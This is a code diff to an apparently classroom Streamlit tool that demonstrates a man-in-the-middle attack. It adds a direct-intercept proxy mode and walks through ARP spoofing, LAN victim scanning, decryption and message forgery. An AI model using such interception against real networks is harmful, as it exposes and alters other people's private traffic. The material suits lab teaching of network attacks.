@@ -64,7 +64,10 @@ TARGET_PASSWORD = "eyadmg8910"       # the password we planted in the list
 def get_proxy() -> MitmProxy:
     px = MitmProxy(listen_host="0.0.0.0", listen_port=PROXY_PORT,
                    target_host=RECEIVER_IP, target_port=APP_PORT,
-                   mode="passive", loot_dir=LOOT_DIR)
+                   mode="passive", loot_dir=LOOT_DIR,
+                   # also accept DIRECT connections on the app port, so the
+                   # sender can simply point at the attacker (no ARP needed)
+                   extra_ports=[APP_PORT])
     px.start()
     return px
 
@@ -406,12 +409,38 @@ with tab0:
 # PHASE 1 — GET IN THE MIDDLE
 # ---------------------------------------------------------------------------
 with tab1:
-    st.subheader("Phase 1 — get between the sender and the receiver (ARP spoofing)")
+    st.subheader("Phase 1 — get between the sender and the receiver")
+
+    my_ip = detect_my_ip()
+    method = st.radio(
+        "Interception method",
+        ["🎯 Direct (reliable — works on any WiFi, no ARP needed)",
+         "🕵️ ARP spoofing (stealthy — needs a WiFi without client isolation)"],
+        help="ARP spoofing silently redirects traffic but many WiFi routers / all "
+             "phone hotspots block client-to-client traffic, so it captures nothing. "
+             "Direct mode always works: the sender simply points at the attacker.")
+
+    if method.startswith("🎯"):
+        st.success(f"**Direct intercept — this attacker is at `{my_ip}`.**")
+        st.markdown(
+            f"1. On the **MITM (here)**: in **① §A** scan and pick the **receiver** so the "
+            f"proxy knows where to relay.\n"
+            f"2. On the **sender**: set **Receiver IP = `{my_ip}`** (this attacker) and "
+            f"**port = {int(st.session_state.get('app_port', APP_PORT))}**, then send.\n"
+            f"3. The message lands in **② Decrypt**. In *Eavesdrop* it's relayed on to the "
+            f"real receiver; in *Cut* it's held for you to forge in **④**.\n\n"
+            f"No ARP, no iptables, no `sudo` — the attacker is literally in the path. "
+            f"This is the mode to use if ARP spoofing captured nothing.")
+        st.caption("Framing for the report: ARP spoofing is how an attacker becomes the "
+                   "path invisibly; here we place the attacker in the path directly so the "
+                   "interception/decryption/forgery is demonstrated reliably.")
+        st.divider()
+
     st.markdown(
         "On the real 3-laptop network the sender sends to the **receiver's real IP** and "
         "has no idea you exist. **ARP spoofing** lies to both — *“I am the receiver”* to "
         "the sender and vice-versa — so their packets detour through this laptop, where "
-        "`iptables` feeds them into your proxy.")
+        "`iptables` feeds them into your proxy. *(Only needed for the ARP method above.)*")
 
     st.markdown("### A. Discover the two victims (scan the LAN)")
     iface = st.text_input("Your WiFi interface", value=st.session_state.get("iface", detect_iface()))
